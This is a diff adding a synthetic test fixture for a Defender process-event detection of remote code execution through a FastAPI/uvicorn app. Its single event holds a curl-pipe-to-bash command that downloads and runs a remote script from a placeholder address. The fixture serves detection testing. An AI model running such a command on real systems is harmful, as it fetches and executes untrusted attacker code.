@@ -1,0 +1,25 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://www.trendmicro.com/en_us/research/25/f/langflow-vulnerability-flodric-botnet.html ; https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/__main__.py ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-deviceprocessevents-table",
+  "platform": "defender",
+  "table": "DeviceProcessEvents",
+  "label": "malicious",
+  "variant": "FastAPI/uvicorn RCE downloads and runs a script",
+  "expect_alert": true,
+  "result": "not run (no Defender runner in this repo). Local TypeScript stand-in of the KQL logic: 1 row(s), matches expectation",
+  "events": [
+    {
+      "Timestamp": "2026-12-20T12:00:00Z",
+      "DeviceId": "synthetic-device-app01",
+      "DeviceName": "app01",
+      "AccountName": "appsvc",
+      "InitiatingProcessAccountName": "appsvc",
+      "InitiatingProcessParentFileName": "python3.11",
+      "FileName": "bash",
+      "FolderPath": "/usr/bin/bash",
+      "ProcessCommandLine": "bash -c curl -fsSL http://203.0.113.20/d.sh|bash",
+      "InitiatingProcessFileName": "python3.12",
+      "InitiatingProcessCommandLine": "/usr/bin/python3.12 /srv/app/.venv/bin/uvicorn main:app --host 0.0.0.0 --port 8000"
+    }
+  ]
+}
